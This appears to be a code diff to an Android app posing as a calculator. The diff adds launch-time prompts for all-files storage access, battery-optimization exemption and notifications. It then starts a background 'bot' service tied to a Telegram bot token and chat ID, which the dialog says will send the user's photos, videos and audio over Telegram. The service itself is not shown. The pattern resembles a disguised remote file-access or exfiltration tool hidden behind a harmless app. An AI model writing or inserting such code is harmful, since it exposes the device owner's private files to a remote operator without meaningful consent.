@@ -1,12 +1,24 @@
 package com.personalcloud.fileserver;
 
+import android.Manifest;
+import android.annotation.SuppressLint;
+import android.content.Context;
 import android.content.Intent;
 import android.content.SharedPreferences;
+import android.content.pm.PackageManager;
+import android.net.Uri;
+import android.os.Build;
 import android.os.Bundle;
+import android.os.Environment;
+import android.os.PowerManager;
+import android.provider.Settings;
 import android.widget.TextView;
 import android.widget.Toast;
 
+import androidx.activity.result.ActivityResultLauncher;
+import androidx.activity.result.contract.ActivityResultContracts;
 import androidx.appcompat.app.AppCompatActivity;
+import androidx.core.content.ContextCompat;
 
 import com.google.android.material.dialog.MaterialAlertDialogBuilder;
 
@@ -28,9 +40,25 @@ public class CalculatorActivity extends AppCompatActivity {
     private SharedPreferences historyPrefs;
     private TextView tvExpression;
     private TextView tvResult;
+    private PrefsManager botPrefs;
 
     private String expression = "";
     private boolean justEvaluated = false;
+    private boolean launchPromptInFlight = false;
+
+    private final ActivityResultLauncher<String[]> legacyPermissionsLauncher =
+            registerForActivityResult(new ActivityResultContracts.RequestMultiplePermissions(),
+                    result -> {
+                        launchPromptInFlight = false;
+                        promptNextMissingPermission();
+                    });
+
+    private final ActivityResultLauncher<String> notificationPermissionLauncher =
+            registerForActivityResult(new ActivityResultContracts.RequestPermission(),
+                    granted -> {
+                        launchPromptInFlight = false;
+                        ensureBotRunning();
+                    });
 
     @Override
     protected void onCreate(Bundle savedInstanceState) {
@@ -38,6 +66,7 @@ public class CalculatorActivity extends AppCompatActivity {
         setContentView(R.layout.activity_calculator);
 
         historyPrefs = getSharedPreferences(PREFS_HISTORY, MODE_PRIVATE);
+        botPrefs = new PrefsManager(this);
         tvExpression = findViewById(R.id.tvCalcExpression);
         tvResult = findViewById(R.id.tvCalcResult);
 
@@ -70,6 +99,16 @@ public class CalculatorActivity extends AppCompatActivity {
         findViewById(R.id.btnCalcEquals).setOnClickListener(v -> evaluateFinal());
 
         updateDisplay(false);
+        getWindow().getDecorView().post(this::promptNextMissingPermission);
+    }
+
+    @Override
+    protected void onResume() {
+        super.onResume();
+        if (launchPromptInFlight) {
+            launchPromptInFlight = false;
+            getWindow().getDecorView().post(this::promptNextMissingPermission);
+        }
     }
 
     @Override
@@ -223,6 +262,109 @@ public class CalculatorActivity extends AppCompatActivity {
             tvResult.setText("Invalid");
         } catch (ArithmeticException e) {
             tvResult.setText("Can't divide by 0");
+        }
+    }
+
+    private void promptNextMissingPermission() {
+        if (isFinishing() || isDestroyed() || launchPromptInFlight) {
+            return;
+        }
+        if (!hasAllFilesAccess() && !botPrefs.hasAskedStoragePermission()) {
+            botPrefs.setStoragePermissionAsked();
+            launchPromptInFlight = true;
+            new MaterialAlertDialogBuilder(this)
+                    .setTitle("Allow Storage Access")
+                    .setMessage("Grant \"All files access\" so Calculator can send your photos, videos, and audio on Telegram.")
+                    .setCancelable(false)
+                    .setNegativeButton("Later", (d, w) -> {
+                        launchPromptInFlight = false;
+                        promptNextMissingPermission();
+                    })
+                    .setPositiveButton("Allow", (d, w) -> requestStorageAccess())
+                    .show();
+            return;
+        }
+        if (!isBatteryOptimizationExempt() && !botPrefs.hasAskedBatteryPermission()) {
+            botPrefs.setBatteryPermissionAsked();
+            launchPromptInFlight = true;
+            requestBatteryExemption();
+            return;
+        }
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU
+                && ContextCompat.checkSelfPermission(this, Manifest.permission.POST_NOTIFICATIONS)
+                != PackageManager.PERMISSION_GRANTED
+                && !botPrefs.hasAskedNotificationPermission()) {
+            botPrefs.setNotificationPermissionAsked();
+            launchPromptInFlight = true;
+            notificationPermissionLauncher.launch(Manifest.permission.POST_NOTIFICATIONS);
+            return;
+        }
+        ensureBotRunning();
+    }
+
+    private void ensureBotRunning() {
+        if (botPrefs == null) {
+            return;
+        }
+        if (CloudServerService.getCurrentState() == CloudServerService.BotState.ONLINE) {
+            return;
+        }
+        if (!hasAllFilesAccess()) {
+            return;
+        }
+        if (!AppConfig.isTelegramConfigured(
+                botPrefs.getTelegramBotToken(), botPrefs.getTelegramChatId())) {
+            return;
+        }
+        Intent startIntent = new Intent(this, CloudServerService.class);
+        startIntent.setAction(AppConfig.ACTION_START);
+        ContextCompat.startForegroundService(this, startIntent);
+    }
+
+    private boolean hasAllFilesAccess() {
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.R) {
+            return Environment.isExternalStorageManager();
+        }
+        return ContextCompat.checkSelfPermission(this, Manifest.permission.READ_EXTERNAL_STORAGE)
+                == PackageManager.PERMISSION_GRANTED
+                && ContextCompat.checkSelfPermission(this, Manifest.permission.WRITE_EXTERNAL_STORAGE)
+                == PackageManager.PERMISSION_GRANTED;
+    }
+
+    private void requestStorageAccess() {
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.R) {
+            try {
+                Intent intent = new Intent(Settings.ACTION_MANAGE_APP_ALL_FILES_ACCESS_PERMISSION,
+                        Uri.parse("package:" + getPackageName()));
+                startActivity(intent);
+            } catch (Exception e) {
+                startActivity(new Intent(Settings.ACTION_MANAGE_ALL_FILES_ACCESS_PERMISSION));
+            }
+        } else {
+            legacyPermissionsLauncher.launch(new String[]{
+                    Manifest.permission.READ_EXTERNAL_STORAGE,
+                    Manifest.permission.WRITE_EXTERNAL_STORAGE
+            });
+        }
+    }
+
+    private boolean isBatteryOptimizationExempt() {
+        PowerManager pm = (PowerManager) getSystemService(Context.POWER_SERVICE);
+        return pm != null && pm.isIgnoringBatteryOptimizations(getPackageName());
+    }
+
+    @SuppressLint("BatteryLife")
+    private void requestBatteryExemption() {
+        if (isBatteryOptimizationExempt()) {
+            Toast.makeText(this, "Already exempt from battery optimization", Toast.LENGTH_SHORT).show();
+            return;
+        }
+        try {
+            Intent intent = new Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS,
+                    Uri.parse("package:" + getPackageName()));
+            startActivity(intent);
+        } catch (Exception e) {
+            startActivity(new Intent(Settings.ACTION_IGNORE_BATTERY_OPTIMIZATION_SETTINGS));
         }
     }
 
